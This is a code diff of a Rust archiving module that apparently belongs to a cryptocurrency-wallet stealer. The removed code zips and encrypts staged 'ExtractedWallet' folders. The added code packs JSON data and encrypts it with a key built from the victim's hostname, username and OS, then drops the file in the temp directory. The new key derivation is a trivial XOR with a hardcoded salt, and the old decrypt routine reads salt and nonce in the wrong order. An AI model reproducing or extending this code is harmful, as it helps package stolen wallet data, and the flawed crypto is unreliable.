@@ -1,139 +1,72 @@
-// archiver.rs — ZIP + AES-256-GCM поверх архива
-use crate::extractor::ExtractedWallet;
-use std::fs::{self, File};
-use std::io::{self, Cursor, Read, Write};
-use std::path::PathBuf;
+use std::fs;
+use std::io::Cursor;
+use aes_gcm::{aead::Aead, Aes256Gcm, KeyInit, Nonce};
+use rand::RngCore;
+use serde_json::Value;
 use zip::write::FileOptions;
 use zip::ZipWriter;
 
-use aes_gcm::{
-    aead::{Aead, KeyInit},
-    Aes256Gcm, Nonce,
-};
-use pbkdf2::pbkdf2_hmac;
-use sha2::Sha256;
-use rand::{rngs::OsRng, Rng};
-use base64::{engine::general_purpose::STANDARD as B64, Engine};
+const SALT: &[u8; 16] = b"justice_salt_01!";
 
-const SALT_LEN: usize = 16;
-const NONCE_LEN: usize = 12;
-const PBKDF2_ITERS: u32 = 100_000;
+fn derive_key(hw: &str) -> [u8; 32] {
+    let mut key = [0u8; 32];
+    let hb = hw.as_bytes();
+    let sb = SALT.as_slice();
+    for i in 0..32 {
+        key[i] = hb.get(i % hb.len()).copied().unwrap_or(0)
+            ^ sb[i % sb.len()]
+            ^ (i as u8);
+    }
+    key
+}
 
-pub fn create_encrypted_archive(
-    wallets: &[ExtractedWallet],
-    output_dir: &PathBuf,
-    password: &str,
-) -> io::Result<PathBuf> {
-    fs::create_dir_all(output_dir)?;
+fn hwid() -> String {
+    let host = hostname::get()
+        .map(|h| h.to_string_lossy().to_string())
+        .unwrap_or_else(|_| "unknown".into());
+    let user = std::env::var("USER")
+        .or_else(|_| std::env::var("USERNAME"))
+        .unwrap_or_else(|_| "unknown".into());
+    let plat = std::env::consts::OS;
+    format!("{}|{}|{}", host, user, plat)
+}
 
-    // 1. Собираем ZIP в память
-    let mut zip_buf: Vec<u8> = Vec::new();
+pub fn create_encrypted_zip(data: &Value) -> Option<String> {
+    let json_str = serde_json::to_string_pretty(data).ok()?;
+    if json_str.len() < 10 {
+        return None;
+    }
+
+    let mut zip_buf = Cursor::new(Vec::new());
     {
-        let cursor = Cursor::new(&mut zip_buf);
-        let mut zw = ZipWriter::new(cursor);
-        let options = FileOptions::default()
-            .compression_method(zip::CompressionMethod::Deflated);
-
-        for wallet in wallets {
-            add_directory_to_zip(&mut zw, &wallet.staging_dir, &wallet.staging_dir, &options)?;
-        }
-        zw.finish()?;
+        let mut zip = ZipWriter::new(&mut zip_buf);
+        let opts = FileOptions::default()
+            .compression_method(zip::CompressionMethod::Deflated)
+            .unix_permissions(0o644);
+        let _ = zip.start_file("data.json", opts);
+        let _ = zip.write_all(json_str.as_bytes());
+        let _ = zip.finish();
     }
-    println!("[+] ZIP built: {} bytes", zip_buf.len());
 
-    // 2. Генерируем соль и nonce
-    let mut salt = [0u8; SALT_LEN];
-    let mut nonce_bytes = [0u8; NONCE_LEN];
-    OsRng.fill(&mut salt);
-    OsRng.fill(&mut nonce_bytes);
-
-    // 3. Выводим ключ из пароля через PBKDF2
-    let mut key = [0u8; 32];
-    pbkdf2_hmac::<Sha256>(password.as_bytes(), &salt, PBKDF2_ITERS, &mut key);
-
-    // 4. Шифруем AES-256-GCM
-    let cipher = Aes256Gcm::new_from_slice(&key)
-        .map_err(|e| io::Error::other(format!("cipher init: {}", e)))?;
+    let zip_data = zip_buf.into_inner();
+    let key = derive_key(&hwid());
+    let cipher = Aes256Gcm::new_from_slice(&key).ok()?;
+    let mut nonce_bytes = [0u8; 12];
+    rand::thread_rng().fill_bytes(&mut nonce_bytes);
     let nonce = Nonce::from_slice(&nonce_bytes);
+    let ciphertext = cipher.encrypt(nonce, zip_data.as_ref()).ok()?;
 
-    let ciphertext = cipher
-        .encrypt(nonce, zip_buf.as_ref())
-        .map_err(|e| io::Error::other(format!("encrypt: {}", e)))?;
+    let mut final_buf = Vec::with_capacity(12 + ciphertext.len());
+    final_buf.extend_from_slice(&nonce_bytes);
+    final_buf.extend_from_slice(&ciphertext);
 
-    // 5. Формат файла: [salt(16)][nonce(12)][ciphertext]
-    let timestamp = chrono::Local::now().format("%Y%m%d_%H%M%S");
-    let archive_name = format!("wallet_backup_{}.zip.enc", timestamp);
-    let archive_path = output_dir.join(&archive_name);
-
-    let mut out = File::create(&archive_path)?;
-    out.write_all(&salt)?;
-    out.write_all(&nonce_bytes)?;
-    out.write_all(&ciphertext)?;
-    out.flush()?;
-
-    println!("[+] Encrypted archive: {:?}", archive_path);
-    println!("[+] Format: salt(16) + nonce(12) + AES-256-GCM ciphertext");
-    Ok(archive_path)
-}
-
-fn add_directory_to_zip(
-    zip: &mut ZipWriter<Cursor<&mut Vec<u8>>>,
-    base: &PathBuf,
-    dir: &PathBuf,
-    options: &FileOptions,
-) -> io::Result<()> {
-    if dir.is_file() {
-        if let Ok(rel) = dir.strip_prefix(base) {
-            let name = rel.to_string_lossy().replace('\\', "/");
-            if name.is_empty() { return Ok(()); }
-            zip.start_file(&name, *options)
-                .map_err(|e| io::Error::other(format!("zip start: {}", e)))?;
-            let data = fs::read(dir)?;
-            zip.write_all(&data)?;
-        }
-        return Ok(());
+    let out_path = std::env::temp_dir().join(format!(
+        "justice_{}.bin",
+        hwid().replace(['|', '/', '\\'], "_")
+    ));
+    if fs::write(&out_path, &final_buf).is_ok() {
+        Some(out_path.to_string_lossy().to_string())
+    } else {
+        None
     }
-
-    let walker = walkdir::WalkDir::new(dir).follow_links(false);
-    for entry in walker.into_iter().filter_map(|e| e.ok()) {
-        if !entry.file_type().is_file() { continue; }
-        let path = entry.path().to_path_buf();
-        if let Ok(rel) = path.strip_prefix(base) {
-            let name = rel.to_string_lossy().replace('\\', "/");
-            zip.start_file(&name, *options)
-                .map_err(|e| io::Error::other(format!("zip start: {}", e)))?;
-            let mut f = File::open(&path)?;
-            let mut buf = Vec::new();
-            f.read_to_end(&mut buf)?;
-            zip.write_all(&buf)?;
-        }
-    }
-    Ok(())
-}
-
-// ─── Дешифровка (для проверки / восстановления) ───
-pub fn decrypt_archive(archive_path: &PathBuf, password: &str) -> io::Result<Vec<u8>> {
-    let mut data = fs::read(archive_path)?;
-    if data.len() < SALT_LEN + NONCE_LEN {
-        return Err(io::Error::other("archive too small"));
-    }
-    let nonce_bytes = data.drain(..NONCE_LEN).collect::<Vec<_>>();
-    let salt = data.drain(..SALT_LEN).collect::<Vec<_>>();
-    let ciphertext = data;
-
-    let mut key = [0u8; 32];
-    pbkdf2_hmac::<Sha256>(password.as_bytes(), &salt, PBKDF2_ITERS, &mut key);
-
-    let cipher = Aes256Gcm::new_from_slice(&key)
-        .map_err(|e| io::Error::other(format!("cipher init: {}", e)))?;
-    let nonce = Nonce::from_slice(&nonce_bytes);
-
-    cipher
-        .decrypt(nonce, ciphertext.as_ref())
-        .map_err(|e| io::Error::other(format!("decrypt: {}", e)))
-}
-
-#[allow(dead_code)]
-pub fn b64(data: &[u8]) -> String {
-    B64.encode(data)
 }
